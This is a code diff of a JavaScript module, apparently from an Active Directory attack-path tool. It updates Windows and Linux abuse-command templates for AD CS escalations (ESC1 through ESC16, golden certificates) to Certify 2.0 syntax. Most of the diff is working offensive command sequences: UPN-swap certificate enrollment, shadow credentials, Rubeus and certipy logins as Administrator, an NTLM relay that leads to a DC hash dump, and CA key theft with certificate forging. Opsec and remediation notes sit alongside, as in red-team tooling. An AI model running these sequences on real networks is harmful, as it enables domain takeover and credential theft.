@@ -126,6 +126,45 @@ function aclTargetOverride(ctx, win) {
   return null;
 }
 
+// pfxLoginWindows logs in with a certificate that Certify 2.0 printed. It prints a PFX in base64, which
+// Rubeus takes as it is, so nothing has to be converted.
+function pfxLoginWindows(user, dom) {
+  return `# Log in with that PFX (a file, or the base64 text Certify prints); this also shows the account's NT hash\n` +
+    `Rubeus.exe asktgt /user:${user} /domain:${dom} /certificate:<pfx_base64> /getcredentials /show /ptt`;
+}
+
+// upnSwapLinux and upnSwapWindows are the shared steps of ESC9, ESC10 and ESC16: give an account you
+// control a Tier-0 name, enroll as it, and put the name back before logging in. With the name still
+// in place the DC would find the victim, not the Tier-0 account.
+function upnSwapLinux(dom, template) {
+  const me = `-u '<attacker>@${dom}' -p '<pass>' -dc-ip <dc_ip>`;
+  return `# Step 1: Take over the victim account and get its NT hash\n` +
+    `certipy shadow auto ${me} -account '<victim>'\n` +
+    `# Step 2: Change the victim's UPN to the account you want\n` +
+    `certipy account update ${me} -user '<victim>' -upn Administrator\n` +
+    `# Step 3: Enroll as the victim (a template that needs a mail address fails until the victim has one)\n` +
+    `certipy req -u '<victim>@${dom}' -hashes ':<victim_nt>' -dc-ip <dc_ip> -ca '<ca>' -template '${template}'\n` +
+    `# Step 4: Put the UPN back before you log in\n` +
+    `certipy account update ${me} -user '<victim>' -upn '<victim>@${dom}'\n` +
+    `# Step 5: Log in with the certificate\n` +
+    `certipy auth -pfx administrator.pfx -domain ${dom} -dc-ip <dc_ip>`;
+}
+function upnSwapWindows(dom, template) {
+  return `# Step 1: Take over the victim account with a shadow credential\n` +
+    `Whisker.exe add /target:<victim>\n` +
+    `# Step 2: Log in as the victim with the certificate and password Whisker printed\n` +
+    `Rubeus.exe asktgt /user:<victim> /domain:${dom} /certificate:<victim_pfx_base64> /password:<pfx_password> /ptt\n` +
+    `# Step 3: From a shell that can write to the victim, change its UPN to the account you want\n` +
+    `Set-DomainObject -Identity '<victim>' -Set @{userprincipalname='Administrator'}\n` +
+    `# Step 4: Enroll as the victim\n` +
+    `Certify.exe request --ca '<ca_fqdn>\\<ca>' --template '${template}'\n` +
+    `# Step 5: Put the UPN back before you log in\n` +
+    `Set-DomainObject -Identity '<victim>' -Set @{userprincipalname='<victim>@${dom}'}\n` +
+    pfxLoginWindows("Administrator", dom) + `\n` +
+    `# Cleanup: remove the shadow credential\n` +
+    `Whisker.exe remove /target:<victim> /deviceid:<device_id>`;
+}
+
 export const EDGE_INTEL = {
   GetChanges: {
     category: "ACL Abuse",
@@ -476,7 +515,7 @@ export const EDGE_INTEL = {
         return `# Step 1: Grant full control on the template if needed, then convert to ESC1 and enroll\n` +
           `Add-DomainObjectAcl -TargetIdentity '${tgtClean}' -PrincipalIdentity '${srcSam}' -Rights All\n` +
           `# Step 2: Request an Administrator certificate (after setting EnrolleeSuppliesSubject)\n` +
-          `Certify.exe request /ca:<ca_fqdn>\\<ca> /template:${tgtClean} /altname:administrator@${dom}`;
+          `Certify.exe request --ca '<ca_fqdn>\\<ca>' --template '${tgtClean}' --upn administrator --sid <administrator_sid>`;
       }
       return `# Shadow Credentials via Whisker or Targeted Kerberoast\nWhisker.exe add /target:${tgtClean}\nSet-DomainObject -Identity '${tgtClean}' -Set @{serviceprincipalname='http/svc'}`;
     },
@@ -543,7 +582,7 @@ export const EDGE_INTEL = {
             : tgtKind === "GPO"
               ? `SharpGPOAbuse.exe --AddComputerTask --TaskName Update --Author NT\\SYSTEM --Command cmd.exe --Arguments "/c net localgroup administrators ${srcSam} /add" --GPOName "${tgtClean}"`
               : tgtKind === "CertTemplate"
-                ? `Certify.exe request /ca:<ca_fqdn>\\<ca> /template:${tgtClean} /altname:administrator@${dom}`
+                ? `Certify.exe request --ca '<ca_fqdn>\\<ca>' --template '${tgtClean}' --upn administrator --sid <administrator_sid>`
                 : `Whisker.exe add /target:${tgtAcct}`;
       const cleanup = tgtKind === "Domain"
         ? `Remove-DomainObjectAcl -TargetIdentity '${tgtAcct}' -PrincipalIdentity '${srcSam}' -Rights DCSync\n` +
@@ -878,17 +917,16 @@ export const EDGE_INTEL = {
       const tpl = stripDomain(srcName);
       const ca = stripDomain(tgtName);
       return `# Needs Enroll right on '${tpl}'; mint an Administrator certificate at '${ca}'\n` +
-        `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${ca}' -template '${tpl}' -upn 'administrator@${dom}'\n` +
+        `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${ca}' -template '${tpl}' -upn 'administrator@${dom}' -sid '<administrator_sid>'\n` +
         `# Authenticate with the issued certificate to obtain TGT & NT hash\n` +
         `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>`;
     },
     windowsAbuse: ({ srcName, tgtName, dom }) => {
       const tpl = stripDomain(srcName);
       const ca = stripDomain(tgtName);
-      return `# Request a certificate with an Administrator SAN from '${ca}'\n` +
-        `Certify.exe request /ca:<ca_fqdn>\\${ca} /template:${tpl} /altname:administrator@${dom}\n` +
-        `# Request a TGT using the issued certificate\n` +
-        `Rubeus.exe asktgt /user:administrator /certificate:cert.pem /ptt`;
+      return `# Request a certificate with an Administrator SAN from '${ca}' (Certify 2.0)\n` +
+        `Certify.exe request --ca '<ca_fqdn>\\${ca}' --template '${tpl}' --upn administrator --sid <administrator_sid>\n` +
+        pfxLoginWindows("administrator", dom);
     },
     opsec: "Logs Event ID 4886 & 4887 on the Enterprise CA with explicit SAN, followed by Event ID 4768 PKINIT TGT.",
     remediation: "Disable CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT on template or enable CT_FLAG_PEND_ALL_REQUESTS (CA Manager Approval).",
@@ -902,16 +940,21 @@ export const EDGE_INTEL = {
     linuxAbuse: ({ srcSam, srcName, tgtName, dom }) => {
       const tpl = stripDomain(srcName);
       const ca = stripDomain(tgtName);
-      return `# Needs Enroll right on '${tpl}'; mint an Administrator certificate at '${ca}'\n` +
-        `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${ca}' -template '${tpl}' -upn 'administrator@${dom}'\n` +
+      return `# Needs Enroll right on '${tpl}'; get an Any Purpose certificate at '${ca}'\n` +
+        `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${ca}' -template '${tpl}'\n` +
+        `# Any Purpose covers the enrollment agent use, so enroll on behalf of Administrator with it\n` +
+        `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${ca}' -template User -on-behalf-of '<NETBIOS>\\administrator' -pfx '<any_purpose>.pfx'\n` +
         `# Authenticate with the issued certificate\n` +
         `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>`;
     },
     windowsAbuse: ({ srcName, tgtName, dom }) => {
       const tpl = stripDomain(srcName);
       const ca = stripDomain(tgtName);
-      return `# Request a certificate with an Administrator SAN from '${ca}'\n` +
-        `Certify.exe request /ca:<ca_fqdn>\\${ca} /template:${tpl} /altname:administrator@${dom}`;
+      return `# Step 1: Request an Any Purpose certificate from '${ca}' (Certify 2.0) and save the PFX it prints\n` +
+        `Certify.exe request --ca '<ca_fqdn>\\${ca}' --template '${tpl}'\n` +
+        `# Step 2: Any Purpose covers the enrollment agent use, so enroll on behalf of Administrator\n` +
+        `Certify.exe request-agent --ca '<ca_fqdn>\\${ca}' --template User --target administrator --agent-pfx <agent_pfx>\n` +
+        pfxLoginWindows("administrator", dom);
     },
     opsec: "Logs CA issuance Event IDs 4886 / 4887 for an Any Purpose template.",
     remediation: "Replace Any Purpose / empty EKU with explicit least-privilege EKUs and enable CA Manager Approval if broad enrollment exists.",
@@ -928,17 +971,18 @@ export const EDGE_INTEL = {
       return `# Step 1: Request Enrollment Agent certificate on '${tpl}' at '${ca}'\n` +
         `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${ca}' -template '${tpl}'\n` +
         `# Step 2: Enroll on behalf of Administrator\n` +
-        `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${ca}' -template User -on-behalf-of 'administrator' -pfx <agent>.pfx\n` +
+        `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${ca}' -template User -on-behalf-of '<NETBIOS>\\administrator' -pfx '<agent>.pfx'\n` +
         `# Step 3: Authenticate with the issued Administrator certificate\n` +
         `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>`;
     },
     windowsAbuse: ({ srcName, tgtName, dom }) => {
       const tpl = stripDomain(srcName);
       const ca = stripDomain(tgtName);
-      return `# Step 1: Request Enrollment Agent certificate on '${tpl}'\n` +
-        `Certify.exe request /ca:<ca_fqdn>\\${ca} /template:${tpl}\n` +
+      return `# Step 1: Request an enrollment agent certificate on '${tpl}' (Certify 2.0) and save the PFX it prints\n` +
+        `Certify.exe request --ca '<ca_fqdn>\\${ca}' --template '${tpl}'\n` +
         `# Step 2: Enroll on behalf of Administrator\n` +
-        `Certify.exe request /ca:<ca_fqdn>\\${ca} /template:User /onbehalfon:${dom}\\administrator /enrollcert:agent.pfx`;
+        `Certify.exe request-agent --ca '<ca_fqdn>\\${ca}' --template User --target administrator --agent-pfx <agent_pfx>\n` +
+        pfxLoginWindows("administrator", dom);
     },
     opsec: "Logs Certificate Request Agent issuance followed by On-Behalf-Of (OBO) enrollment in CA Event IDs 4886/4887.",
     remediation: "Restrict Certificate Request Agent templates to trusted enrollment servers or require CA Manager Approval + Issuance Requirements.",
@@ -955,15 +999,25 @@ export const EDGE_INTEL = {
       return `# Step 1: Back up & convert '${tpl}' into ESC1\n` +
         `certipy template -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -template '${tpl}' -write-default-configuration\n` +
         `# Step 2: Request Administrator cert at '${ca}'\n` +
-        `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${ca}' -template '${tpl}' -upn 'administrator@${dom}'\n` +
+        `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${ca}' -template '${tpl}' -upn 'administrator@${dom}' -sid '<administrator_sid>'\n` +
         `# Step 3: Authenticate with the issued certificate\n` +
         `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>\n` +
         `# Cleanup: restore original template configuration\n` +
         `certipy template -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -template '${tpl}' -write-configuration ${tpl}.json`;
     },
-    windowsAbuse: () =>
-      `# Convert the template to ESC1, enroll, then restore original flags\n` +
-      `Modify template msPKI-Certificate-Name-Flag via AD PowerShell/StandIn, request cert with Certify.exe, then restore original template flags.`,
+    windowsAbuse: ({ srcName, tgtName, dom }) => {
+      const tpl = stripDomain(srcName);
+      const ca = stripDomain(tgtName);
+      return `# Step 1: See the template's settings now. Each switch in the next step flips one setting, so leave out those that are already right\n` +
+        `Certify.exe enum-templates --template '${tpl}'\n` +
+        `# Step 2: Turn '${tpl}' into ESC1: requester names the subject, client logon allowed, no approval, no signatures\n` +
+        `Certify.exe manage-template --template '${tpl}' --supply-subject --client-auth --manager-approval --authorized-signatures 0\n` +
+        `# Step 3: Request an Administrator certificate (you also need Enroll; manage-template --enroll <your_sid> grants it)\n` +
+        `Certify.exe request --ca '<ca_fqdn>\\${ca}' --template '${tpl}' --upn administrator --sid <administrator_sid>\n` +
+        pfxLoginWindows("administrator", dom) + `\n` +
+        `# Cleanup: run the switches you used once more to flip them back, with the old number of signatures\n` +
+        `Certify.exe manage-template --template '${tpl}' --supply-subject --client-auth --manager-approval --authorized-signatures <old_number>`;
+    },
     opsec: "Triggers Event ID 5136 inside CN=Certificate Templates,CN=Public Key Services,CN=Configuration.",
     remediation: "Remove non-Tier-0 write ACEs from Certificate Template objects.",
     references: ["SpecterOps Certified Pre-Owned: ESC4", "MITRE ATT&CK T1649"]
@@ -975,12 +1029,13 @@ export const EDGE_INTEL = {
     summary: "Enterprise CA enforces EDITF_ATTRIBUTESUBJECTALTNAME2, allowing requesters on any auth-enabled template to supply an arbitrary SAN.",
     linuxAbuse: ({ srcSam, tgtName, dom }) =>
       `# Request a User certificate with an Administrator SAN\n` +
-      `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -template User -upn 'administrator@${dom}'\n` +
+      `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -template User -upn 'administrator@${dom}' -sid '<administrator_sid>'\n` +
       `# Authenticate with the issued certificate\n` +
       `certipy auth -pfx administrator.pfx -dc-ip <dc_ip>`,
-    windowsAbuse: ({ tgtName }) =>
-      `# Request a User certificate with an Administrator SAN\n` +
-      `Certify.exe request /ca:<ca_fqdn>\\${stripDomain(tgtName)} /template:User /altname:administrator`,
+    windowsAbuse: ({ tgtName, dom }) =>
+      `# Request a User certificate with an Administrator SAN (Certify 2.0)\n` +
+      `Certify.exe request --ca '<ca_fqdn>\\${stripDomain(tgtName)}' --template User --upn administrator --sid-url <administrator_sid>\n` +
+      pfxLoginWindows("administrator", dom),
     opsec: "CA request logs SAN extension (Event IDs 4886/4887) + PKINIT TGT (4768).",
     remediation: "Disable flag on CA: certutil -config - -setreg policy\\EditFlags -EDITF_ATTRIBUTESUBJECTALTNAME2 && net stop certsvc && net start certsvc",
     references: ["SpecterOps Certified Pre-Owned: ESC6", "MITRE ATT&CK T1649"]
@@ -995,7 +1050,7 @@ export const EDGE_INTEL = {
       `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -add-officer '${srcSam}'\n` +
       `# Step 2: Enable SubCA template and request Administrator cert\n` +
       `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -enable-template SubCA\n` +
-      `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -template SubCA -upn 'administrator@${dom}'\n` +
+      `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -template SubCA -upn 'administrator@${dom}' -sid '<administrator_sid>'\n` +
       `# Step 3: Approve the pending request, retrieve the cert, and authenticate\n` +
       `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -issue-request <request_id>\n` +
       `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -retrieve <request_id>\n` +
@@ -1003,9 +1058,24 @@ export const EDGE_INTEL = {
       `# Cleanup: disable SubCA template and remove temporary CA officer\n` +
       `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -disable-template SubCA\n` +
       `certipy ca -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca '${stripDomain(tgtName)}' -remove-officer '${srcSam}'`,
-    windowsAbuse: ({ tgtName }) =>
-      `# Enable EDITF_ATTRIBUTESUBJECTALTNAME2 on the CA\n` +
-      `certutil -config <ca_fqdn>\\${stripDomain(tgtName)} -setreg policy\\EditFlags +EDITF_ATTRIBUTESUBJECTALTNAME2`,
+    windowsAbuse: ({ tgtName, dom }) => {
+      const ca = `'<ca_fqdn>\\${stripDomain(tgtName)}'`;
+      return `# Step 1: With ManageCA, give yourself the officer role (Certify 2.0; the same command takes it away again)\n` +
+        `Certify.exe manage-ca --ca ${ca} --officer <your_sid>\n` +
+        `# Step 2: Publish the SubCA template, unless the CA already offers it\n` +
+        `Certify.exe manage-ca --ca ${ca} --template SubCA\n` +
+        `# Step 3: Request an Administrator certificate. The CA denies it: keep the request ID and the private key\n` +
+        `Certify.exe request --ca ${ca} --template SubCA --upn administrator --sid <administrator_sid>\n` +
+        `# Step 4: With ManageCertificates (officer), issue the denied request and download it\n` +
+        `Certify.exe manage-ca --ca ${ca} --issue-id <request_id>\n` +
+        `Certify.exe request-download --ca ${ca} --id <request_id> --private-key <private_key_base64>\n` +
+        pfxLoginWindows("administrator", dom) + `\n` +
+        `# Or turn on ESC6 instead (takes effect after the CA service restarts)\n` +
+        `Certify.exe manage-ca --ca ${ca} --esc6\n` +
+        `# Cleanup: run the officer and template commands again to undo them\n` +
+        `Certify.exe manage-ca --ca ${ca} --officer <your_sid>\n` +
+        `Certify.exe manage-ca --ca ${ca} --template SubCA`;
+    },
     opsec: "Triggers CA configuration change Event IDs 4890 / 4899 and high-risk officer role grants.",
     remediation: "Remove ManageCA and ManageCertificates permissions from non-Tier-0 CA Administrator groups.",
     references: ["SpecterOps Certified Pre-Owned: ESC7", "MITRE ATT&CK T1649"]
@@ -1032,11 +1102,15 @@ export const EDGE_INTEL = {
     category: "ADCS",
     mitre: "T1557 / T1649 (NTLM Relay to ADCS Web Enrollment - ESC8)",
     summary: "CA HTTP Web Enrollment endpoint accepts NTLM authentication without Extended Protection for Authentication (EPA), permitting relayed Domain Controller coercion.",
-    linuxAbuse: ({ tgtName, dc }) =>
+    linuxAbuse: ({ tgtName, dom, dc }) =>
       `# Terminal 1: Start ADCS relay listener targeting CA '${stripDomain(tgtName)}' web enrollment\n` +
       `impacket-ntlmrelayx -t 'http://<ca_host>/certsrv/certfnsh.asp' --adcs --template DomainController\n` +
       `# Terminal 2: Coerce Domain Controller authentication\n` +
-      `nxc smb ${dc} -u '<user>' -p '<pass>' -M coerce_plus -o LISTENER=<attacker_ip>`,
+      `nxc smb ${dc} -u '<user>' -p '<pass>' -M coerce_plus -o LISTENER=<attacker_ip>\n` +
+      `# Step 3: Log in as the DC with the certificate the relay saved, and get its NT hash\n` +
+      `certipy auth -pfx '<dc_name>.pfx' -dc-ip <dc_ip>\n` +
+      `# Step 4: Dump the domain with that hash\n` +
+      `impacket-secretsdump -hashes ':<dc_nt>' -just-dc-ntlm '${dom}/<dc_name$>@${dc}'`,
     windowsAbuse: () =>
       `# Relay coerced DC machine account NTLM auth toward CA HTTP /certsrv/certfnsh.asp\n` +
       `Relay coerced DC machine account NTLM auth toward CA HTTP /certsrv/certfnsh.asp.`,
@@ -1056,9 +1130,10 @@ export const EDGE_INTEL = {
         `# Step 2: Obtain TGT carrying ${stripDomain(tgtName)} privileges\n` +
         `certipy auth -pfx <user>.pfx -dc-ip <dc_ip>`;
     },
-    windowsAbuse: ({ srcName }) =>
-      `# Enroll in the ESC13 template and request a TGT\n` +
-      `Certify.exe request /ca:<ca_fqdn>\\<ca> /template:${stripDomain(srcName)}\nRubeus.exe asktgt /user:<user> /certificate:cert.pem /ptt`,
+    windowsAbuse: ({ srcName, dom }) =>
+      `# Enroll in the ESC13 template (Certify 2.0)\n` +
+      `Certify.exe request --ca '<ca_fqdn>\\<ca>' --template '${stripDomain(srcName)}'\n` +
+      pfxLoginWindows("<user>", dom),
     opsec: "Logs CA issuance Event IDs 4886/4887 and Kerberos PKINIT TGT Event ID 4768 with the linked group SID injected into the PAC.",
     remediation: "Remove msDS-OIDToGroupLink from the issuance policy OID or restrict Certificate-Enrollment permissions on the template.",
     references: ["SpecterOps Certified Pre-Owned: ESC13", "MITRE ATT&CK T1649"]
@@ -1072,8 +1147,8 @@ export const EDGE_INTEL = {
       `# Request a certificate using the enrollment right\n` +
       `certipy req -u '${srcSam}@${dom}' -p '<pass>' -dc-ip <dc_ip> -ca <ca_name> -template '${stripDomain(tgtName)}'`,
     windowsAbuse: ({ tgtName }) =>
-      `# Request a certificate via Certify\n` +
-      `Certify.exe request /ca:<ca_fqdn>\\<ca> /template:${stripDomain(tgtName)}`,
+      `# Request a certificate via Certify 2.0\n` +
+      `Certify.exe request --ca '<ca_fqdn>\\<ca>' --template '${stripDomain(tgtName)}'`,
     opsec: "Standard CA issuance Event IDs 4886 and 4887.",
     remediation: "Restrict Certificate-Enrollment ACEs to explicit security groups that require certificates.",
     references: ["BloodHound CE Edge: Enroll"]
@@ -1264,11 +1339,22 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     mitre: "T1649 (Steal or Forge Authentication Certificates)",
     summary: "This computer hosts an Enterprise CA. Local admin on it can back up the CA's private key and forge a certificate for any account, which authenticates as that account until the CA certificate expires.",
     linuxAbuse: ({ dom }) =>
-      `# Back up the CA private key, forge an Administrator cert, and authenticate\n` +
-      `certipy ca -backup -ca '<CA name>' -u '<admin>@${dom}' -p '<pass>' -target <ca_host>\ncertipy forge -ca-pfx '<CA name>.pfx' -upn administrator@${dom}\ncertipy auth -pfx administrator_forged.pfx`,
-    windowsAbuse: () =>
-      `# Export the CA certificate & private key, then forge an Administrator cert\n` +
-      `SharpDPAPI.exe certificates /machine\nForgeCert.exe --CaCertPath ca.pfx --CaCertPassword <pw> --Subject CN=User --SubjectAltName administrator@<domain> --NewCertPath admin.pfx --NewCertPassword <pw>`,
+      `# Back up the CA certificate and private key\n` +
+      `certipy ca -backup -ca '<CA name>' -u '<admin>@${dom}' -p '<pass>' -target <ca_host>\n` +
+      `# Forge an Administrator certificate\n` +
+      `certipy forge -ca-pfx '<CA name>.pfx' -upn 'administrator@${dom}' -sid '<administrator_sid>'\n` +
+      `# Log in with it\n` +
+      `certipy auth -pfx administrator_forged.pfx -dc-ip <dc_ip>`,
+    windowsAbuse: ({ dom }) =>
+      `# On the CA host, as a local admin: export the CA certificate and private key\n` +
+      `SharpDPAPI.exe certificates /machine\n` +
+      `# Or with Certify 2.0\n` +
+      `Certify.exe manage-self --dump-certs\n` +
+      `# Forge an Administrator certificate with that PFX\n` +
+      `Certify.exe forge --ca-cert <ca_pfx> --upn administrator --sid <administrator_sid>\n` +
+      `# Or with ForgeCert\n` +
+      `ForgeCert.exe --CaCertPath ca.pfx --CaCertPassword <pw> --Subject CN=User --SubjectAltName administrator@${dom} --NewCertPath admin.pfx --NewCertPassword <pw>\n` +
+      pfxLoginWindows("administrator", dom),
     opsec: "No CA issuance event is logged for a forged certificate; watch for CA key backup and PKINIT logons with certificates the CA never issued.",
     remediation: "Treat CA servers as Tier-0: only Tier-0 admins may log on, and protect the CA key with an HSM.",
     references: ["SpecterOps Certified Pre-Owned: DPERSIST1", "BloodHound edge: GoldenCert"]
@@ -1278,12 +1364,8 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     category: "ADCS",
     mitre: "T1649 (No Security Extension - ESC9)",
     summary: "The source holds GenericAll or GenericWrite over an account that can enroll in a template with CT_FLAG_NO_SECURITY_EXTENSION, and a DC is not in Full Enforcement. Setting that account's UPN to a Tier-0 name yields a certificate the DC maps to the Tier-0 account.",
-    linuxAbuse: ({ dom }) =>
-      `# Shadow-cred victim, temporarily set UPN to Administrator, enroll, restore UPN, and auth\n` +
-      `certipy shadow auto -u '<attacker>@${dom}' -p '<pass>' -account <victim>\ncertipy account update -u '<attacker>@${dom}' -p '<pass>' -user <victim> -upn Administrator\ncertipy req -u '<victim>@${dom}' -hashes <victim_nt> -ca <ca> -template <template>\ncertipy account update -u '<attacker>@${dom}' -p '<pass>' -user <victim> -upn <victim>@${dom}\ncertipy auth -pfx administrator.pfx -domain ${dom}`,
-    windowsAbuse: () =>
-      `# Add shadow credentials, set victim UPN to Administrator, and enroll\n` +
-      `Whisker.exe add /target:<victim>\nSet-ADUser <victim> -UserPrincipalName Administrator\nCertify.exe request /ca:<ca> /template:<template>`,
+    linuxAbuse: ({ dom }) => upnSwapLinux(dom, "<template>"),
+    windowsAbuse: ({ dom }) => upnSwapWindows(dom, "<template>"),
     opsec: "UPN changes on the victim (Event ID 4738) followed by an issuance (4887) and a PKINIT logon (4768) as another account.",
     remediation: "Set StrongCertificateBindingEnforcement=2 on every DC, remove CT_FLAG_NO_SECURITY_EXTENSION, and remove the write right over the victim.",
     references: ["Certipy 4.0: ESC9 and ESC10", "MITRE ATT&CK T1649"]
@@ -1293,12 +1375,18 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     category: "ADCS",
     mitre: "T1649 (Weak Certificate Mapping - ESC10)",
     summary: "A DC maps certificates by UPN without a strong binding (StrongCertificateBindingEnforcement=0, or the Schannel UPN mapping bit). Write access over any account that can enroll in a client-auth template becomes a certificate for a Tier-0 account.",
-    linuxAbuse: ({ dom }) =>
-      `# Shadow-cred victim, set UPN to Administrator, enroll, and authenticate\n` +
-      `certipy shadow auto -u '<attacker>@${dom}' -p '<pass>' -account <victim>\ncertipy account update -u '<attacker>@${dom}' -p '<pass>' -user <victim> -upn Administrator\ncertipy req -u '<victim>@${dom}' -hashes <victim_nt> -ca <ca> -template User\ncertipy auth -pfx administrator.pfx`,
-    windowsAbuse: () =>
-      `# Add shadow credentials, set victim UPN to Administrator, and enroll\n` +
-      `Whisker.exe add /target:<victim>\nSet-ADUser <victim> -UserPrincipalName Administrator\nCertify.exe request /ca:<ca> /template:User`,
+    linuxAbuse: ({ dom, dc }) =>
+      upnSwapLinux(dom, "User") + `\n` +
+      `# If only the Schannel mapping is weak: clear the SPNs of a computer you control (note them first), give it a DC's DNS name, and enroll as it\n` +
+      `bloodyAD -d ${dom} -u '<attacker>' -p '<pass>' --host ${dc} set object '<victim_computer$>' servicePrincipalName\n` +
+      `certipy account update -u '<attacker>@${dom}' -p '<pass>' -dc-ip <dc_ip> -user '<victim_computer$>' -dns '<dc_fqdn>'\n` +
+      `certipy req -u '<victim_computer$>@${dom}' -hashes ':<victim_nt>' -dc-ip <dc_ip> -ca '<ca>' -template Machine\n` +
+      `# Then open an LDAP shell as that DC\n` +
+      `certipy auth -pfx '<dc_name>.pfx' -dc-ip <dc_ip> -ldap-shell\n` +
+      `# Cleanup: give the computer its own DNS name and SPNs back\n` +
+      `certipy account update -u '<attacker>@${dom}' -p '<pass>' -dc-ip <dc_ip> -user '<victim_computer$>' -dns '<old_dns_name>'\n` +
+      `bloodyAD -d ${dom} -u '<attacker>' -p '<pass>' --host ${dc} set object '<victim_computer$>' servicePrincipalName -v '<old_spn>'`,
+    windowsAbuse: ({ dom }) => upnSwapWindows(dom, "User"),
     opsec: "UPN changes on the victim (4738), then a certificate logon for a different account.",
     remediation: "Set StrongCertificateBindingEnforcement=2 and clear the UPN bit (0x4) from Schannel CertificateMappingMethods on every DC.",
     references: ["Certipy 4.0: ESC9 and ESC10", "Microsoft KB5014754"]
@@ -1308,12 +1396,8 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     category: "ADCS",
     mitre: "T1649 (CA-wide Missing SID Extension - ESC16)",
     summary: "The CA leaves the SID security extension out of every certificate (DisableExtensionList) and a DC is not in Full Enforcement, so every client-auth template behaves like ESC9 for an attacker with write access over an account that can enroll.",
-    linuxAbuse: ({ dom }) =>
-      `# Set victim UPN to Administrator, enroll, and authenticate\n` +
-      `certipy account update -u '<attacker>@${dom}' -p '<pass>' -user <victim> -upn Administrator\ncertipy req -u '<victim>@${dom}' -hashes <victim_nt> -ca <ca> -template User\ncertipy auth -pfx administrator.pfx`,
-    windowsAbuse: () =>
-      `# Set victim UPN to Administrator and enroll\n` +
-      `Set-ADUser <victim> -UserPrincipalName Administrator\nCertify.exe request /ca:<ca> /template:User`,
+    linuxAbuse: ({ dom }) => upnSwapLinux(dom, "User"),
+    windowsAbuse: ({ dom }) => upnSwapWindows(dom, "User"),
     opsec: "Issuance without szOID_NTDS_CA_SECURITY_EXT and a certificate logon for a different account.",
     remediation: "Remove 1.3.6.1.4.1.311.25.2 from the CA's DisableExtensionList and set StrongCertificateBindingEnforcement=2 on every DC.",
     references: ["Certipy 5: ESC16", "Microsoft KB5014754"]
@@ -1361,13 +1445,37 @@ bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host <dc> set object '<DN of ${s
     category: "ADCS Escalation",
     mitre: "T1649 (Steal or Forge Authentication Certificates / ESC14)",
     summary: "Principal can modify altSecurityIdentities on the target user/computer (ESC14), letting an attacker map an attacker-controlled certificate directly to the victim account.",
-    linuxAbuse: ({ srcSam, tgtName, dom, dc }) =>
-      `# Map an attacker certificate onto altSecurityIdentities, then authenticate via PKINIT\n` +
-      `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' set object '${stripDomain(tgtName)}' altSecurityIdentities -v 'X509:<I>DC=...,CN=<CA><SR><reversed_serial>'\n` +
-      `gettgtpkinit.py -cert-pfx attacker.pfx '${dom}/${stripDomain(tgtName)}' tgt.ccache`,
-    windowsAbuse: ({ tgtName }) =>
-      `# Map an attacker certificate onto altSecurityIdentities\n` +
-      `Set-ADUser -Identity '${stripDomain(tgtName)}' -Add @{altSecurityIdentities='X509:<I>...<SR>...'}`,
+    linuxAbuse: ({ srcSam, tgtName, tgtKind, dom, dc }) => {
+      const tgt = tgtKind === "Computer" ? computerSam(tgtName) : stripDomain(tgtName);
+      const me = `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>'`;
+      return `# Step 1: Get a certificate that holds no UPN, such as a computer certificate from the default Machine template\n` +
+        `certipy req -u '<computer$>@${dom}' -p '<computer_pass>' -dc-ip <dc_ip> -ca '<ca>' -template Machine -out attacker\n` +
+        `# Step 2: Read its SHA-1 thumbprint, in lower case without colons\n` +
+        `openssl pkcs12 -in attacker.pfx -nokeys -passin pass: | openssl x509 -noout -fingerprint -sha1 | cut -d= -f2 | tr -d : | tr A-F a-f\n` +
+        `# Step 3: Note the mappings the target has now (step 4 replaces them)\n` +
+        `${me} get object '${tgt}' --attr altSecurityIdentities\n` +
+        `# Step 4: Map your certificate to the target\n` +
